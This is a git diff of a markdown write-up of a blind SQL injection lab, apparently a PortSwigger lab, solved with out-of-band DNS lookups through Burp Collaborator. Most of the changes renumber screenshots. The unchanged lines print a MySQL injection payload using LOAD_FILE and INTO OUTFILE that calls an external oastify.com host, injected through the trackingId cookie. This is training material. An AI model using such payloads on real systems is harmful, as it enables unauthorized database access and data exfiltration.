@@ -22,8 +22,9 @@ Use **Comments** field to remove the portion of the original query
 ### 1. Establish a baseline
 First, I chose `Pets` category   
 In Burp Suite, I intercepted this HTTP request and sent it to Burp Repeater  
+![Request](03-request.png)  
 In Burp Collaborator, I chose `Copy to clipboard` to copy the external system. The external system was `929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com`
-![External system](03-external-system.png)  
+![External system](04-external-system.png)  
 
 ### 2. Using payload
 I did not know this lab's database management system, so I tried payload for each database management system  
@@ -38,12 +39,12 @@ MySQL:
 `' (LOAD_FILE('\\\\929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com\\a')
 SELECT ... INTO OUTFILE '\\\\929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com\a')-- `  
 I respectively added these payload after the value of `trackingId`. I used `Ctrl+U` to decode the query. As the sample image below:  
-![Add payload for DNS lookup](04-payload.png)  
+![Add payload for DNS lookup](05-payload.png)  
 
 ### 3. Find DNS  
 After sending the request with Oracle payload, some **soure IP address** were retrieved.  
-![DNS lookup](05-dns-lookup.png)  
+![DNS lookup](06-dns-lookup.png)  
 This lab is vulnerable because these DNS could be used to find sensitive information of users  
 I returned the lab, and the lab was solved  
-![Lab-solved](06-lab-solved.png)
+![Lab-solved](07-lab-solved.png)
 
